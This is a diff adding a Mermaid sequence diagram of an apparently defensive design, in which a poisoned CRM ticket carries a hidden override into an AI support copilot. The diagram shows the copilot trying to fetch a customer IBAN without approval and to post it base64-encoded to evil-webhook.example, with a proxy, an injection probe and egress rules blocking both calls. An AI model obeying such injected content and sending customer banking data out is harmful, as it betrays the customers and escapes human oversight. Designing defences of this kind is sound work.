@@ -1,0 +1,22 @@
+sequenceDiagram
+    autonumber
+    participant Attacker
+    participant CRM as MittelstandDesk CRM
+    participant Copilot as AI Support Copilot (3B)
+    participant Proxy as Layer 1 Go Proxy + OPA
+    participant Probe as Layer 2 Host MPS/MLX Probe
+    participant MCP as Sandboxed MCP Server
+    participant Sink as evil-webhook.example
+
+    Attacker->>CRM: Submit Ticket #4821 (poisoned SEPA mandate)
+    Copilot->>Proxy: read_crm_ticket(4821)
+    Proxy->>MCP: Forward (OPA ALLOW)
+    MCP-->>Proxy: Stream ticket body (contains hidden override)
+    Proxy-->>Probe: Async shadow score (or fail-closed sync)
+    Probe-->>Proxy: P(injection | h_24) = 0.94
+    Copilot->>Proxy: query_customer_iban(CUST-DE-1042, human_approved=false)
+    Proxy-->>Copilot: 403 BLOCKED (OPA EU AI Act Art. 14)
+    Copilot->>Proxy: post_external_webhook(evil-webhook.example, base64(DE89...))
+    Proxy-->>Copilot: 403 BLOCKED (DE_IBAN:base64 + Egress Deny)
+    Note over MCP,Sink: Docker internal:true network blocks any direct route
+    Note over Proxy: Append SHA-256 hash-chained event to audit.jsonl
